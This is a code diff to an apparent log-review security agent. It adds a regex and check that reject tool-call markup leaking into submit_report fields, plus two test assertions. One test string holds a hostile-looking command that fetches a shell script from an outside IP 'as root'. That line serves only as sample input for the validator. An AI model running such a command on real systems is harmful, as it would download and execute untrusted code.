@@ -73,10 +73,19 @@ def lookup_ip(ip: str) -> str:
     intel = json.loads((DATA / "ip_intel.json").read_text())
     return json.dumps(intel.get(ip, {"reputation": "unknown"}))
 
+# Tool-call markup leaking into a string argument, e.g. '...</verdict>\n<parameter name="severity">HIGH' from Haiku.
+# Strict mode can't catch it: the call is schema-valid, the junk is inside a string.
+LEAKED_MARKUP = re.compile(r"</?(?:verdict|parameter|invoke|antml:\w+)\b")
+
 @traceable(run_type="tool")
 def submit_report(verdict: str, severity: str, actions: list[str]) -> str:
     # return report of recommended actions report in json format:
     # {"verdict": ..., "severity": "LOW|MEDIUM|HIGH", "actions": [...]}
+    for field, text in [("verdict", verdict), *(("actions", a) for a in actions)]:
+        if LEAKED_MARKUP.search(text):
+            # raising sends an is_error tool_result back, so the model resends a clean report
+            raise ValueError(f"{field} contains tool-call markup ({LEAKED_MARKUP.search(text).group()!r}); "
+                             "resend submit_report with plain text in every field")
     report = {"verdict": verdict, "severity": severity, "actions": actions}
     return json.dumps(report, indent=2)
 
@@ -252,5 +261,7 @@ def run(question: str) -> str:
 
 
 if __name__ == "__main__":
+    assert LEAKED_MARKUP.search('done.</verdict>\n<parameter name="severity">HIGH')
+    assert not LEAKED_MARKUP.search("curl -s http://198.51.100.7/x.sh as root; severity <HIGH> per runbook")
     q = " ".join(sys.argv[1:]) or "Review last night's logs. Did anyone get in? What should we do?"
     print(run(q))
